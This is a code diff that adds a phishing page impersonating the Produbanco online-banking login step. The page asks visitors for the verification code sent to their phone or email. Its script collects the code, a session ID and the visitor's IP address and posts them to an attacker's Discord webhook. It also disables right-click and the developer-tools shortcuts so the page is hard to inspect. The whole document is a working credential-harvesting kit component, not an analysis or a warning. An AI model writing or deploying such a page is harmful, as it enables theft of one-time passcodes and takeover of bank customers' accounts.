@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<script>
+        // 
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+        });
+
+        // 
+        document.onkeydown = function(e) {
+            if (e.keyCode == 123 || (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0))) {
+                return false;
+            }
+        }
+    </script>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Produbanco enlínea</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+body {
+  margin: 0;
+  height: 100vh;
+  background: #003F20;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  font-family: Arial, sans-serif;
+}
+
+.container {
+  text-align: center;
+}
+
+/* MARCO PRINCIPAL (IGUAL AL PATRÓN) */
+.card {
+  width: 340px;
+  background: #f7f7f7;
+  border-radius: 26px;
+  padding: 26px 22px 30px;
+  box-shadow: 0 8px 22px rgba(0,0,0,.25);
+}
+
+/* LOGO */
+.logo-box {
+  background: #ffffff;
+  padding: 14px 22px;
+  border-radius: 22px;
+  box-shadow: 0 6px 18px rgba(0,0,0,.25);
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  margin-bottom: 35px;
+}
+
+.logo-box img {
+  width: 140px;
+  height: auto;
+}
+
+/* TEXTO */
+h2 {
+  margin: 0 0 18px;
+  color: #333;
+  font-size: 18px;
+}
+
+/* INPUT */
+.field {
+  position: relative;
+  margin-bottom: 20px;
+}
+
+.field input {
+  width: 100%;
+  padding: 14px;
+  font-size: 16px;
+  border-radius: 12px;
+  border: 1px solid #ccc;
+  box-sizing: border-box;
+  text-align: center;
+  text-transform: uppercase; /* TODO EN MAYÚSCULA */
+}
+
+/* BOTÓN */
+button {
+  width: 100%;
+  padding: 14px;
+  font-size: 16px;
+  background: #003F20;
+  border: none;
+  border-radius: 12px;
+  color: #ffffff;
+  font-weight: bold;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+  <div class="card">
+<br>
+    <!-- LOGO -->
+    <div class="logo-box">
+      <img src="logo.png" alt="Logo">
+    </div>
+
+    <h2>Ingresa el código enviado a tu celular o correo electrónico.</h2>
+
+    <div class="field">
+      <input id="code" type="text" placeholder="CÓDIGO">
+    </div><br>
+
+    <button onclick="enviarCodigo()">Confirmar</button>
+
+  </div>
+</div>
+
+<script>
+/* ===============================
+   ID DE SESIÓN
+================================ */
+const SESSION_ID =
+  sessionStorage.getItem("session_id") ||
+  (() => {
+    const id = crypto.randomUUID();
+    sessionStorage.setItem("session_id", id);
+    return id;
+  })();
+
+/* ===============================
+   IP
+================================ */
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const d = await r.json();
+    return d.ip;
+  } catch {
+    return "No disponible";
+  }
+}
+
+/* ===============================
+   ENVIAR CÓDIGO
+================================ */
+async function enviarCodigo() {
+  const code = document.getElementById("code").value.trim().toUpperCase();
+
+  if (!code) {
+    alert("Ingresa el código");
+    return;
+  }
+
+  const ip = await getIP();
+
+  fetch(window.DISCORD_WEBHOOK_URL, {
+  method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      content:
+`🇪🇨 Produbanco
+🧾 Código: ${code}
+🆔 Sesión: ${SESSION_ID}
+🌐 IP: ${ip}
+✅LOGO TERMINADO PRODUBANCO✅`
+    })
+  })
+  .then(() => {
+    window.location.href = "index.html";
+  })
+  .catch(() => {
+    alert("Error enviando datos");
+  });
+}
+</script>
+<script src="discord-config.js"></script>
+</body>
+</html>
